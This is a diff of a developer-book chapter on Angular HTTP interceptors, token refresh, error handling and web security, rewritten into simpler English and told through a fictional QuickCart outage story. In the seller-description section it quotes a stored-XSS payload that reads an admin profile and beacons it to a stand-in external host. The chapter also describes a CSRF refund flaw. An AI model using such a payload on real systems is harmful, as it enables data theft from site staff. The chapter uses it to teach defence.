@@ -7,7 +7,32 @@ summary: How a 401 storm logged out hundreds of QuickCart shoppers, and how func
 
 ## In short
 
-Every QuickCart screen talks to the backend through `HttpClient`. In year 3 that conversation turns dangerous: tokens expire mid-flight, mobile networks drop, errors arrive without a name, and attackers probe seller content and the cookie-authenticated Admin. Modern Angular gives you one place to handle it all: a short chain of **functional interceptors** around a **fetch-based backend**, with per-request flags carried by **`HttpContextToken`**. Around it sits Angular's built-in security: escaping, sanitisation, XSRF support, CSP nonces and Trusted Types. This chapter builds QuickCart's production chain, and explains why the safest token is one the browser never sees.
+Every QuickCart screen talks to the backend through `HttpClient`. In year 3, this becomes dangerous:
+
+- tokens (login passes) expire while requests are running;
+- mobile networks drop;
+- errors arrive with no name;
+- attackers test seller content and the Admin app, which logs in with cookies.
+
+Modern Angular gives you one place to handle all of it: a short chain of **functional interceptors** around a **fetch-based backend**, with settings for each request carried by **`HttpContextToken`**. Around it is Angular's built-in security: escaping, sanitisation, XSRF support, CSP nonces and Trusted Types. This chapter builds QuickCart's production chain. It also explains why the safest token is one that the browser never sees.
+
+## Words you need
+
+| Word | Simple meaning |
+|---|---|
+| Interceptor | A function that every request and response passes through |
+| Access token | A short-lived pass that proves who you are |
+| Refresh token | A pass used to get a new access token |
+| Single-flight | Only one copy of a job runs; the others wait for it |
+| Trace ID | One ID that follows a request through all systems |
+| Idempotent | Safe to repeat; twice gives the same result as once |
+| Cache | A saved copy of an answer |
+| XSS | An attacker's script running on your page |
+| Sanitise | Remove the dangerous parts of HTML |
+| CSP | A browser rule list for what a page may load and run |
+| CSRF / XSRF | Another site makes your browser send a request |
+| BFF | A server made for one frontend that keeps the tokens |
+| CORS | The server's rules for requests from other websites |
 
 > **Go deeper:** the [Security and Identity track](#sec-story) covers this chapter's security parts in full: the [BFF and token-handler pattern](#sec-oauth-flows/h-the-bff-and-token-handler-pattern-tokens-never-reach-the-browser), [CSRF and SameSite](#sec-owasp-web-api/h-6-csrf-and-samesite-requests-the-user-never-meant) and [how to validate a JWT](#sec-tokens).
 
@@ -15,15 +40,15 @@ Every QuickCart screen talks to the backend through `HttpClient`. In year 3 that
 
 ### Monday 09:00, year 3: the 401 storm
 
-Monday, 09:17. The support queue chimes, then chimes again, and by 09:30 it's one continuous sound. A support agent leans over the partition: "Is the site logging people out on purpose?" Every dashboard is green. And the feature everybody was proud of at breakfast is quietly signing QuickCart's most loyal customers out of their own accounts.
+It is Monday, 09:17. The support queue makes a sound, then another, and by 09:30 it does not stop. A support agent leans over the desk wall: "Is the site logging people out on purpose?" Every dashboard is green. But the feature that everybody was proud of at breakfast is silently signing QuickCart's most loyal customers out of their own accounts.
 
-**08:45.** The Storefront team ships **My QuickCart**, an account dashboard that fires **14 requests in parallel** on load: profile, addresses, orders, wishlist, loyalty points, coupons and more.
+**08:45.** The Storefront team releases **My QuickCart**, an account dashboard. When it loads, it sends **14 requests at the same time**: profile, addresses, orders, wishlist, loyalty points, coupons and more.
 
-**09:00.** Access tokens live 15 minutes. Last month the identity team switched on **refresh-token rotation with reuse detection**, which is good practice: each refresh token works once, and if a used one comes back, the server assumes theft and revokes the session.
+**09:00.** Access tokens live for 15 minutes. Last month, the identity team turned on **refresh token rotation with reuse detection**, which is good practice. Each refresh token works only once. If a used one comes back, the server assumes it was stolen and ends the session.
 
-**09:17.** First ticket: *"Your site keeps logging me out."* By 11:00 there are **380**.
+**09:17.** The first support ticket: *"Your site keeps logging me out."* By 11:00 there are **380**.
 
-**09:40.** Chetan Mehta, the SRE lead, posts a graph: `POST /auth/refresh` is at **14 times** its normal rate and **38%** of calls fail with `400 invalid_grant`. Vivek Chauhan, who owns the APIs and the BFF, pulls one shopper's log:
+**09:40.** Chetan Mehta, the SRE lead, posts a graph. `POST /auth/refresh` is at **14 times** its normal rate, and **38%** of calls fail with `400 invalid_grant`. Vivek Chauhan, who owns the APIs and the BFF, finds one shopper's log:
 
 ```plaintext
 09:15:02.110  GET  /api/me/orders   401   access token expired   (13 more 401s follow)
@@ -32,9 +57,9 @@ Monday, 09:17. The support queue chimes, then chimes again, and by 09:30 it's on
 09:15:02.300  shopper signed out
 ```
 
-"Every request does its own refresh," Vivek says. "The first wins. The other thirteen look exactly like a thief replaying a stolen token."
+"Every request does its own refresh," Vivek says. "The first one wins. The other thirteen look exactly like a thief using a stolen token again."
 
-Riya Malhotra, who leads the Storefront team, opens the interceptor Tarun wrote in launch month:
+Riya Malhotra, who leads the Storefront team, opens the interceptor that Tarun wrote in the launch month:
 
 ```ts
 // auth.interceptor.ts, launch month (simplified)
@@ -53,42 +78,42 @@ export class AuthInterceptor implements HttpInterceptor {
 }
 ```
 
-One request at a time, it works. Fourteen at once, it's a stampede. On Asha's phone it's worse. She's a shopper in the APAC pilot with a budget Android phone and patchy data, so her 401s trickle back over four seconds and some refreshes start *after* others have finished.
+With one request at a time, it works. With fourteen at once, they all rush together. On Asha's phone it is worse. She is a shopper in the APAC (Asia and Pacific) test group with a cheap Android phone and weak data. Her 401 errors (not logged in) arrive slowly over four seconds. So some refreshes start *after* others have finished.
 
 ### 11:40: "Something went wrong"
 
-Ishita opens her order **QC-20417** and sees *"Something went wrong. Please try again."* Her screenshot has no time and no reference. That hour there are **11,000 exceptions** on `GET /api/orders/{id}`. "Which one is Ishita's?" Nobody knows. The Storefront never sends a `traceparent` header, and the toast throws away the response body that holds a `traceId`.
+Ishita opens her order **QC-20417** and sees *"Something went wrong. Please try again."* Her screenshot has no time and no reference number. In that hour, there are **11,000 errors** on `GET /api/orders/{id}`. "Which one is Ishita's?" Nobody knows. The Storefront never sends a `traceparent` header (the tracking ID), and the pop-up message throws away the response body that holds a `traceId`.
 
 ### 14:15: Asha's train
 
-Real-user telemetry shows **7%** of API calls from budget phones in the APAC pilot ending with status `0`: the connection dropped. Product pages show an empty grid. By 14:40 Yash Saxena, the eager junior developer, has a PR that adds `retry(3)` to every request. Riya reviews it kindly: "Good instinct. But 'every request' includes `POST /api/orders`." Pallavi Shah, the payments lead, reads over her shoulder. "If the app retries a payment I didn't ask it to retry, we're going to have a long conversation."
+Data from real users shows that **7%** of API calls from cheap phones in the APAC test group end with status `0`: the connection dropped. Product pages show an empty grid. By 14:40, Yash Saxena, the keen junior developer, has a pull request that adds `retry(3)` to every request. Riya reviews it kindly: "Good idea. But 'every request' includes `POST /api/orders`." Pallavi Shah, the payments lead, reads over her shoulder. "If the app retries a payment that I did not ask it to retry, we will have a long talk."
 
 ### 16:30: the seller description
 
-A security researcher opens a seller account. Their listing description contains:
+A security researcher opens a seller account. Their product description contains:
 
 ```html
 <p>Great headphones!</p>
 <img src="x" onerror="fetch('/api/admin/me').then(r => r.text()).then(t => navigator.sendBeacon('https://researcher.example/c', t))">
 ```
 
-On the Storefront, Angular's sanitiser strips `onerror`. But Admin's **listing review** screen uses a third-party preview widget that writes the description straight into `element.innerHTML`. The payload runs in a support agent's browser and beacons out the agent's profile. The `HttpOnly` cookie wasn't stolen. "It didn't need the cookie," Riya says. "It *was* the agent."
+On the Storefront, Angular's sanitiser removes `onerror`. But the **listing review** screen in Admin uses a preview widget from another company. It writes the description straight into `element.innerHTML`. The attack code runs in a support agent's browser and sends the agent's profile to the attacker. The `HttpOnly` cookie was not stolen. "It did not need the cookie," Riya says. "It *was* the agent."
 
 ### Friday: the pentest report
 
-One **High** finding: *CSRF on `POST /api/refunds`.* Admin's session cookie was set to `SameSite=None` for an embedded reporting iframe, and an old endpoint accepts form posts with no anti-forgery check. A hidden form on *any* website can refund an order while an agent is signed in. "In theory," says Vivek. "I don't do theory with refunds," says Pallavi.
+One **High** finding (from a paid security test): *CSRF on `POST /api/refunds`.* Admin's session cookie was set to `SameSite=None` for an embedded reporting frame, and an old endpoint accepts form posts with no anti-forgery check. A hidden form on *any* website can refund an order while an agent is signed in. "In theory," says Vivek. "I do not accept theory when refunds are involved," says Pallavi.
 
 ### The whiteboard
 
-Naina Oberoi, the CTO, writes five lines (*logouts, untraceable errors, flaky networks, XSS, CSRF*) and asks: "What does it cost, and what happens at 3 a.m.?"
+Naina Oberoi, the CTO, writes five lines (*logouts, errors we cannot trace, weak networks, XSS, CSRF*) and asks: "What does it cost, and what happens at 3 a.m.?"
 
-"One chain and a few rules," you say. "Every request already passes through one place. We make it smart: one token refresh at a time, a trace ID on every call, retries only where safe, errors with a reference. Then the rules: Angular sanitises and nobody bypasses it, the server sanitises too, CSP and Trusted Types back it up, and Admin gets XSRF tokens. Later, tokens move into a BFF. About a week. And at 3 a.m., Chetan gets a trace ID instead of a screenshot."
+"One chain and a few rules," you say. "Every request already goes through one place. We make that place smart: one token refresh at a time, a trace ID on every call, retries only where safe, and errors with a reference number. Then the rules: Angular sanitises and nobody switches it off, the server sanitises too, CSP and Trusted Types protect us as a second layer, and Admin gets XSRF tokens. Later, tokens move into a BFF. It takes about a week. And at 3 a.m., Chetan gets a trace ID and not a screenshot."
 
-> **Mini-challenge:** In the war room, someone suggests the quick fix: "Make access tokens live 24 hours instead of 15 minutes. Fewer expiries, fewer storms." What does that buy, and what does it cost?
+> **Small test:** In the meeting, someone suggests a quick fix: "Make access tokens live 24 hours instead of 15 minutes. Fewer expiries, fewer storms." What do you gain, and what does it cost?
 
 <details><summary>Answer</summary>
 
-It delays the storm; it doesn't end it. Fourteen parallel 401s still race at hour 24, just less often. Meanwhile a stolen access token works for a day instead of 15 minutes, and access tokens usually can't be revoked before they expire. Fix the stampede with single-flight refresh, and keep tokens short-lived.
+It only delays the storm. Fourteen 401 errors at the same time still race at hour 24, just less often. Meanwhile, a stolen access token works for a day instead of 15 minutes, and access tokens usually cannot be cancelled before they expire. Fix the rush with single-flight refresh, and keep tokens short-lived.
 
 </details>
 
@@ -96,38 +121,51 @@ It delays the storm; it doesn't end it. Fourteen parallel 401s still race at hou
 
 ### `HttpClient`: a typed post office
 
-`HttpClient` is a counter: you hand over a letter and get a tracking slip, an `Observable`. **Nothing is sent until someone subscribes**, and **every subscription sends it again** (which is exactly how `retry` works). And **the type is a promise, not a check**: `http.get<Product>(url)` tells the compiler "trust me", so if Vivek renames `price`, your code compiles and shows `undefined`. At important boundaries, validate; `httpResource` has a `parse` option that pairs well with Zod. `HttpParams` is **immutable** (`params.set()` returns a new object), and Angular 22.3 added `HttpClient.query()` for the new HTTP `QUERY` method, a safe request that may carry a body.
+`HttpClient` is like a post office counter. You hand over a letter and get a tracking slip, an `Observable`. Remember:
 
-**A worked example: the rename that compiled.** Vivek renames `price` to `unitPrice` in the product DTO on a Tuesday. The Storefront still declares `http.get<Product>(url)` with `price: number`. The build is green, because the compiler only checked your *declaration* against your *template*. In production, `{{ p.price | currency }}` gets `undefined`, and the currency pipe renders an empty string: no error, no NaN, just a tile with no price. A `parse` function at the boundary (or a contract test, [Chapter 14](#ng-testing/h-contract-tests-with-the-net-api)) turns that silent blank into a loud failure on the day Vivek's change lands.
+- **Nothing is sent until someone subscribes.**
+- **Every subscription sends it again** (this is exactly how `retry` works).
+- **The type is a promise, not a check.** `http.get<Product>(url)` tells the compiler "trust me". If Vivek renames `price`, your code still compiles and shows `undefined`. At important boundaries, check the data. `httpResource` has a `parse` option that works well with Zod.
+- **`HttpParams` cannot be changed** (`params.set()` returns a new object).
+- Angular 22.3 added `HttpClient.query()` for the new HTTP `QUERY` method, a safe request that can carry a body.
 
-> **Boundary check:** `HttpClient` moves bytes and tells the compiler a story about their shape. It doesn't validate, cache, retry or authenticate by itself; every one of those is a choice you add, in the chain or at the call site.
+**A worked example: the rename that compiled.** On a Tuesday, Vivek renames `price` to `unitPrice` in the product data object. The Storefront still declares `http.get<Product>(url)` with `price: number`. The build passes, because the compiler only compared your *declaration* with your *template*. In production, `{{ p.price | currency }}` gets `undefined`, and the currency pipe shows an empty string. There is no error and no NaN, just a product box with no price. A `parse` function where the data enters (or a contract test, [Chapter 14](#ng-testing/h-contract-tests-with-the-net-api)) turns this silent gap into a clear error on the day Vivek's change arrives.
 
-**Edge cases and exceptions:**
+> **Limits:** `HttpClient` moves data and tells the compiler what shape you expect. By itself, it does not check, cache, retry or log in. You add each of these, in the chain or where you make the call.
 
-- **Two subscribers, two requests.** A template with two `async` pipes on the same observable fires the request twice. Share it, or read it once into a signal with `toSignal` or `httpResource`.
-- **`params.set()` without reassigning** does nothing, because `HttpParams` is immutable. The request silently goes without the filter. Always write `params = params.set(...)`.
+**Special cases:**
+
+- **Two subscribers, two requests.** A template with two `async` pipes on the same observable sends the request twice. Share it, or read it once into a signal with `toSignal` or `httpResource`.
+- **`params.set()` without storing the result** does nothing, because `HttpParams` cannot be changed. The request silently goes without the filter. Always write `params = params.set(...)`.
 
 ### The backend: fetch is the default in v22
 
-Under the counter sits the **backend**, which talks to the network. **In Angular 22, `FetchBackend` is the default**, so SSR on Node needs no XHR emulation and `withFetch()` is **deprecated** (delete it). Fetch can't report *upload* progress, so for a progress bar, opt back into XHR with `withXhr()` (shape only; check the HTTP guide for your version).
+Under the counter is the **backend**, the part that talks to the network. **In Angular 22, `FetchBackend` is the default.** So server-side rendering on Node does not need to imitate XHR, and `withFetch()` is **deprecated** (delete it). Fetch cannot report *upload* progress. So if you need a progress bar, switch back to XHR with `withXhr()` (shape only; check the HTTP guide for your version).
 
 ```text
 your code -> HttpClient -> interceptor chain
           -> FetchBackend -> network
 ```
 
-**An exception worth knowing:** seller image uploads in Admin need a progress bar, so that one app opts back into XHR with `withXhr()`. The Storefront, which never uploads, stays on fetch. If your monitoring SDK only tracks XHR, check it after the switch (see the war stories below).
+**One exception to know:** sellers upload images in Admin and need a progress bar, so that one app switches back to XHR with `withXhr()`. The Storefront never uploads, so it stays on fetch. If your monitoring tool only watches XHR, check it after the switch (see the war stories below).
 
 ### Interceptors: security lanes at the airport
 
-An interceptor is a function every request passes through on the way out, and every response passes back through on the way in. Picture airport security: passengers go through lane 1, 2, 3, then board; coming home they pass the lanes **in reverse**. A lane can stamp the passenger (add a header), turn them back early (return a cached response), send them again (retry), or swap their boarding pass and send them again (refresh a token). Where the analogy breaks: a retry sends the passenger back through only the lanes *after* the retry lane, not the whole airport, which is exactly why the order of the array matters.
+An interceptor is a function that every request goes through on the way out, and every response goes through on the way back. Think of airport security: passengers go through lane 1, 2, 3, then get on the plane. When they come home, they go through the lanes **in reverse**. A lane can:
+
+- stamp the passenger (add a header);
+- send them back early (return a saved response);
+- send them through again (retry);
+- change their boarding pass and send them again (refresh a token).
+
+The example is not perfect in one way. A retry only sends the passenger back through the lanes *after* the retry lane, not the whole airport. This is exactly why the order in the array matters.
 
 ```ts
 export const helloInterceptor: HttpInterceptorFn = (req, next) =>
   next(req.clone({ setHeaders: { 'X-Client': 'storefront' } }));   // requests are immutable: clone
 ```
 
-It runs in an **injection context**, so call `inject()` at the top of the function, never in later callbacks. Register the chain once with `provideHttpClient(withInterceptors([...]))`:
+The interceptor runs in an **injection context**, so call `inject()` at the top of the function, never in later callbacks. Register the chain once with `provideHttpClient(withInterceptors([...]))`:
 
 ```mermaid
 sequenceDiagram
@@ -152,28 +190,28 @@ sequenceDiagram
   C-->>API: typed body
 ```
 
-> **Aha!** Array order is the order on the way out, so the **first** interceptor sees the request first and the response **last**. Put wrapping concerns first (correlation, error mapping) and per-attempt concerns last, nearest the network (auth).
+> **Key idea:** The order in the array is the order on the way out. So the **first** interceptor sees the request first and the response **last**. Put things that wrap everything first (tracking ID, error handling). Put things done on each try last, closest to the network (auth, the login header).
 
-> **Mini-challenge:** Yash swaps the order to `[authInterceptor, retryInterceptor]`. A request gets a 503, and while it waits to retry, another request refreshes the token. What goes wrong?
+> **Small test:** Yash changes the order to `[authInterceptor, retryInterceptor]`. A request gets a 503, and while it waits to retry, another request refreshes the token. What goes wrong?
 
 <details><summary>Answer</summary>
 
-With auth *outside* retry, auth stamps the token once and retry re-sends that already-stamped request, so the retry carries the **old, expired token** and gets a 401. With retry outside auth, every attempt flows through auth again and picks up the current token.
+With auth *outside* retry, auth adds the token once, and retry sends that same request again. So the retry carries the **old, expired token** and gets a 401. With retry outside auth, every try goes through auth again and uses the current token.
 
 </details>
 
-> **Boundary check:** interceptors see only traffic that goes through `HttpClient`. A direct `fetch()` call, an `<img src>`, a third-party SDK's own network code and a service worker's requests all bypass the chain, so "every request gets a trace ID and a token" really means "every `HttpClient` request does".
+> **Limits:** interceptors only see traffic that goes through `HttpClient`. A direct `fetch()` call, an `<img src>`, the network code of another company's library and the requests of a service worker all skip the chain. So "every request gets a trace ID and a token" really means "every `HttpClient` request does".
 
-**Edge cases and exceptions:**
+**Special cases:**
 
-- **`inject()` inside a callback** (in `catchError` or `switchMap`) throws, because the injection context has ended by then. Inject at the top of the function and close over the result.
-- **A second `provideHttpClient()`** in a lazy route's `providers` creates a separate `HttpClient` with **none** of the root's interceptors: requests from that route skip auth and correlation. Add `withRequestsMadeViaParent()` there if you really need a child client, or, better, don't provide it twice.
+- **`inject()` inside a callback** (in `catchError` or `switchMap`) throws an error, because the injection context has ended. Inject at the top of the function and use the saved result inside.
+- **A second `provideHttpClient()`** in the `providers` of a lazy route creates a separate `HttpClient` with **none** of the root's interceptors. Requests from that route skip auth and tracking. If you really need a child client, add `withRequestsMadeViaParent()` there. It is better not to provide it twice.
 
-> **Legacy vs modern:** Class interceptors implementing `HttpInterceptor`, registered via `HTTP_INTERCEPTORS` with `HttpClientModule` (deprecated since v18), were ordered by provider position, which could be scattered across modules. `withInterceptorsFromDi()` keeps old ones running while you migrate.
+> **Old vs new:** Class interceptors implement `HttpInterceptor` and are registered with `HTTP_INTERCEPTORS` and `HttpClientModule` (deprecated since v18). Their order came from the position of the providers, which could be spread across modules. `withInterceptorsFromDi()` keeps old ones working while you move over.
 
 ### `HttpContextToken`: sticky notes on the envelope
 
-Some requests need special treatment: "don't cache this", "I'll handle errors myself", "this *is* the refresh call". A fake header would travel to the server. Instead, attach **typed sticky notes that never leave the browser**:
+Some requests need special treatment: "do not cache this", "I will handle errors myself", "this *is* the refresh call". A fake header would be sent to the server. Instead, attach **typed sticky notes that never leave the browser**:
 
 ```ts
 export const SILENT_ERRORS = new HttpContextToken<boolean>(() => false);   // typed, with a default
@@ -181,15 +219,15 @@ http.get<Coupon>('/api/coupons/WELCOME10', { context: new HttpContext().set(SILE
 // in an interceptor:  if (req.context.get(SILENT_ERRORS)) { ... }
 ```
 
-The context is **mutable and shared** with clones, so one interceptor can leave a note for another: QuickCart's correlation interceptor writes the trace ID going out, and the error interceptor reads it when a failure comes back.
+The context **can be changed and is shared** with copies of the request. So one interceptor can leave a note for another. QuickCart's tracking interceptor writes the trace ID on the way out, and the error interceptor reads it when an error comes back.
 
-> **Boundary check:** a context token can change what *your* interceptors do and nothing else. If the server must behave differently (a different API version, a dry run), that's a real header or query parameter, documented in the API contract.
+> **Limits:** a context token can change what *your* interceptors do and nothing else. If the server must behave differently (a different API version, a test run), use a real header or query parameter, written in the API contract.
 
-**An exception worth knowing: retries share the note.** Because the context travels with clones, every retry attempt sees the same values. That's what you want for `TRACE_ID`, and a trap if an interceptor writes a counter there expecting a fresh one per attempt.
+**One exception to know: retries share the note.** The context goes with each copy, so every retry sees the same values. That is what you want for `TRACE_ID`. It is a trap if an interceptor writes a counter there and expects a new one for each try.
 
 ### Single-flight token refresh: one person goes to the key cutter
 
-The office door code changes at 9:00. Fourteen colleagues each phone security for the new code; security sees fourteen calls for one badge and locks it. The fix: **the first person phones, everyone else waits, and the new code is shared.** In code, keep *one* in-flight refresh observable and hand it to every caller:
+The office door code changes at 9:00. Fourteen workers each phone security for the new code. Security sees fourteen calls for one badge and locks it. The fix: **the first person phones, everyone else waits, and the new code is shared.** In code, keep *one* running refresh observable and give it to everyone who asks:
 
 ```mermaid
 sequenceDiagram
@@ -209,25 +247,25 @@ sequenceDiagram
   A->>A: replay all 14 with the new token
 ```
 
-Three details make it production-grade:
+Three details make it ready for production:
 
-1. **Stragglers.** On Asha's network, a request sent with the *old* token can return 401 *after* the refresh finished. If the token it was sent with isn't the current one, replay with the current one; don't refresh again.
-2. **Refresh failure** means the session is over: clear the token and pass the *original* 401 up so the error interceptor sends the shopper to sign in.
-3. **No loops.** The replay goes to `next()`, *downstream* of the auth interceptor, so it never comes back through it.
+1. **Late answers.** On Asha's network, a request sent with the *old* token can return 401 *after* the refresh has finished. If the token it was sent with is not the current one, send it again with the current one. Do not refresh again.
+2. **If the refresh fails**, the session is over. Delete the token and pass the *original* 401 on, so the error interceptor sends the shopper to sign in.
+3. **No loops.** The repeated request goes to `next()`, *below* the auth interceptor, so it never goes through it again.
 
-Add **proactive refresh** a minute before expiry so most users never see a 401.
+Add **early refresh** one minute before the token expires, so most users never see a 401.
 
-Here's the dashboard load from 09:15:02, replayed before and after the fix:
+This is the dashboard load from 09:15:02, before and after the fix:
 
 | | Launch-month interceptor | Single-flight refresh |
 |---|---|---|
 | 401s from the 14 parallel calls | 14 | 14 |
 | `POST /auth/refresh` calls | 14 | **1** |
 | Refreshes rejected as token reuse | 13, and the session is revoked | 0 |
-| Replayed API calls | 1 | 14, all with the new token |
-| What the shopper sees | Signed out | A dashboard a moment slower than usual |
+| Repeated API calls | 1 | 14, all with the new token |
+| What the shopper sees | Signed out | A dashboard that is slightly slower than usual |
 
-Where the key-cutter analogy breaks: the office has one front desk, but a browser has as many as the shopper has **tabs**. Each tab has its own memory, so each tab has its own single flight.
+The key code example is not perfect in one way. The office has one front desk, but a browser has as many as the shopper has **tabs**. Each tab has its own memory, so each tab runs its own single flight.
 
 ```mermaid
 sequenceDiagram
@@ -242,57 +280,62 @@ sequenceDiagram
   Note over T1,T2: both tabs are signed out
 ```
 
-> **Boundary check:** single-flight refresh is per JavaScript context: one tab, one worker. It doesn't coordinate tabs or fix a refresh endpoint that is itself down, and behind a BFF it isn't needed at all.
+> **Limits:** single-flight refresh works inside one JavaScript environment: one tab, one worker. It does not coordinate tabs, and it does not fix a refresh endpoint that is down. Behind a BFF, you do not need it at all.
 
-**Edge cases and exceptions:**
+**Special cases:**
 
-- **Several tabs.** Coordinate across tabs with the Web Locks API (`navigator.locks.request('qc-refresh', ...)`) or a `BroadcastChannel`, so one tab refreshes and the others read the result. Some identity providers also allow a short reuse grace period for a just-rotated refresh token; check yours. The BFF ends the problem entirely.
-- **A laptop that slept.** Timers pause during sleep, so the proactive refresh fires late, after expiry. The 401 path handles it; that's why you need both.
+- **Several tabs.** Coordinate across tabs with the Web Locks API (`navigator.locks.request('qc-refresh', ...)`) or a `BroadcastChannel`, so one tab refreshes and the others read the result. Some identity providers also allow a short time in which a just-used refresh token works again. Check yours. The BFF removes the problem completely.
+- **A laptop that was asleep.** Timers stop during sleep, so the early refresh runs late, after the token has expired. The 401 path handles this. That is why you need both.
 
-> **Mini-challenge:** Asha opens My QuickCart in two tabs on her phone and leaves both for twenty minutes. Both proactive timers fire within a second of each other. With the code in this chapter, what happens, and what's the smallest fix?
+> **Small test:** Asha opens My QuickCart in two tabs on her phone and leaves both for twenty minutes. Both early refresh timers run within a second of each other. With the code in this chapter, what happens, and what is the smallest fix?
 
 <details><summary>Answer</summary>
 
-Each tab has its own `AuthSession`, so both send a refresh with the same cookie. The first rotates it; the second looks like a replay, and reuse detection signs Asha out of both tabs. The smallest fix: take a Web Lock, then re-check whether another tab already refreshed before calling the endpoint. The durable fix is the BFF.
+Each tab has its own `AuthSession`, so both send a refresh with the same cookie. The first one changes the token. The second looks like a stolen token used again, and reuse detection signs Asha out of both tabs. The smallest fix: take a Web Lock, then check again whether another tab has already refreshed before you call the endpoint. The lasting fix is the BFF.
 
 </details>
 
-> **Watch out!** The refresh call passes through your interceptors too. Mark it with a `SKIP_AUTH` context token, or auth attaches an expired token to the request meant to replace it.
+> **Watch out!** The refresh call goes through your interceptors too. Mark it with a `SKIP_AUTH` context token. If not, auth adds an expired token to the request that is meant to replace it.
 
 ### Errors that explain themselves: ProblemDetails
 
-ASP.NET Core describes errors in a standard shape, **Problem Details** (RFC 9457, successor to RFC 7807), sent as `application/problem+json`, once Vivek adds `builder.Services.AddProblemDetails()`:
+ASP.NET Core describes errors in a standard shape called **Problem Details** (RFC 9457, which replaced RFC 7807), sent as `application/problem+json`. It does this after Vivek adds `builder.Services.AddProblemDetails()`:
 
 ```json
 { "title": "Order temporarily unavailable", "status": 503, "detail": "We couldn't load this order right now.",
   "traceId": "00-4bf92f3577b34da6a3ce929d0e0e4736-00f067aa0ba902b7-01" }
 ```
 
-Validation failures add an `errors` dictionary that [Chapter 8](#ng-forms) maps onto form fields. QuickCart's error interceptor turns *every* failure into one `ApiError` with a `kind` the UI can switch on (`offline`, `timeout`, `validation`, `unauthenticated`, `server` and so on) plus a trace ID. In recent ASP.NET Core versions `traceId` holds the full W3C ID; its middle 32 hex characters are the **trace ID**, which Application Insights stores as `operation_Id`. Show the first eight to the user ("Ref 4BF92F35") and support finds the server trace in seconds.
+Validation errors add an `errors` dictionary, which [Chapter 8](#ng-forms) puts onto form fields. QuickCart's error interceptor turns *every* failure into one `ApiError` object. It has a `kind` that the screen can switch on (`offline`, `timeout`, `validation`, `unauthenticated`, `server` and so on) plus a trace ID. In recent ASP.NET Core versions, `traceId` holds the full W3C ID. The 32 hex characters in the middle are the **trace ID**, which Application Insights stores as `operation_Id`. Show the first eight to the user ("Ref 4BF92F35"), and support finds the server trace in seconds.
 
-**The everyday analogy:** a hospital wristband. A patient can't explain their own medical history, but anyone can read the band and pull the right file. "Something went wrong" is a patient with no band.
+**The everyday example:** a hospital wristband. A patient cannot explain their whole medical history, but anyone can read the band and find the right file. "Something went wrong" is like a patient with no band.
 
-**Edge cases and exceptions:**
+**Special cases:**
 
-- **Errors that aren't Problem Details.** A gateway or load balancer in front of the API can answer a `502` with its own HTML page. Then `err.error` is a string, so `toApiError` keeps the **client's** trace ID, which still finds the request in the logs if the gateway forwarded `traceparent`.
-- **Blob and text responses.** For a request made with `responseType: 'blob'`, the error body arrives as a `Blob` too. Read it with `await err.error.text()` and parse it yourself before mapping.
+- **Errors that are not Problem Details.** A gateway or load balancer in front of the API may answer a `502` with its own HTML page. Then `err.error` is a string. So `toApiError` keeps the **browser's** trace ID, which still finds the request in the logs if the gateway passed on `traceparent`.
+- **Blob and text responses.** For a request with `responseType: 'blob'`, the error body arrives as a `Blob` too. Read it with `await err.error.text()` and parse it yourself before you convert it.
 
-> **Boundary check:** the `detail` text is shown to customers, so it must never contain stack traces, SQL or internal hostnames. ASP.NET Core only adds exception details in development; check that production configuration really is production.
+> **Limits:** customers see the `detail` text, so it must never contain stack traces (code error details), SQL or internal server names. ASP.NET Core only adds error details in development. Check that your production settings really are production settings.
 
 ### Correlation IDs: a passport stamp from the browser
 
-The [observability chapter](#services-observability) shows how the W3C **`traceparent`** header carries one trace ID through every backend service. QuickCart's missing hop was the browser. If the Storefront starts the trace, the ID exists *before* the request leaves the phone, so even a request that never reaches the server has an ID.
+The [observability chapter](#services-observability) shows how the W3C **`traceparent`** header carries one trace ID through every backend service. QuickCart's missing step was the browser. If the Storefront starts the trace, the ID exists *before* the request leaves the phone. So even a request that never reaches the server has an ID.
 
 ```plaintext
 traceparent: 00-4bf92f3577b34da6a3ce929d0e0e4736-00f067aa0ba902b7-01
              version  trace ID: same for the whole journey   parent span ID   01 = sampled
 ```
 
-Why not a custom `X-Correlation-ID`? Application Insights, OpenTelemetry and API Management understand `traceparent` automatically and build a span tree from it; a custom header is one flat ID every service must be taught to read. Two rules: **first-party URLs only** (elsewhere it leaks IDs, and a custom header on a cross-origin call triggers a CORS preflight), and **one owner** (if the Application Insights JavaScript SDK also adds correlation headers, pick one and check the network tab; [Chapter 16](#ng-azure-deploy) sets up the SDK). Support can now query `union requests, dependencies, exceptions | where operation_Id == "4bf92f35..."` and see Ishita's whole journey.
+Why not your own `X-Correlation-ID` header? Application Insights, OpenTelemetry and API Management understand `traceparent` by default and build a tree of steps from it. A custom header is just one ID that you must teach every service to read. There are two rules:
 
-**An exception worth knowing: the sampled flag is a request.** The browser sends `01`, "sampled". Many backends use a parent-based sampler that respects the parent's decision, so every browser-started trace may be kept at full rate. If ingestion costs jump after this change, check the sampler configuration.
+- **Send it only to your own URLs.** To other URLs, it leaks IDs. Also, a custom header on a call to another origin causes a CORS preflight (an extra check request).
+- **One owner.** If the Application Insights JavaScript library also adds tracking headers, choose one and check the network tab. [Chapter 16](#ng-azure-deploy) sets up the library.
 
-Here's that journey end to end, from the failed call to the support query:
+Support can now run `union requests, dependencies, exceptions | where operation_Id == "4bf92f35..."` and see Ishita's whole journey.
+
+**One exception to know: the "sampled" flag is a request.** The browser sends `01`, which means "record this". Many backends use a sampler that follows the parent's choice. So every trace started in the browser may be kept in full. If your logging costs jump after this change, check the sampler settings.
+
+This is that journey from start to end, from the failed call to the support search:
 
 ```mermaid
 sequenceDiagram
@@ -314,10 +357,10 @@ sequenceDiagram
 
 A retry turns most of Asha's dropped connections into a short pause, if you follow four rules:
 
-1. **Only retry what's safe to repeat.** `GET`, `HEAD` and `OPTIONS` are *idempotent*: twice equals once. `POST /api/orders` is not. A write that must be retried needs an **idempotency key** the server de-duplicates ([Messaging Chapter 2](#messaging-delivery)).
-2. **Only retry failures that might pass**: status `0`, `408`, `429`, `502`, `503`, `504` and timeouts. A `400` fails forever; a `500` is usually a bug.
-3. **Back off exponentially, with jitter**: wait longer each time and pick a *random* delay up to that ceiling. Without jitter, ten thousand phones that failed together retry in the same millisecond, the **thundering herd**. Honour `Retry-After`.
-4. **Retry in one layer only.** Three layers that each make three attempts turn one tap into 27 calls ([Services Chapter 5](#services-resilience), [System Design: resilience](#sd-resilience)).
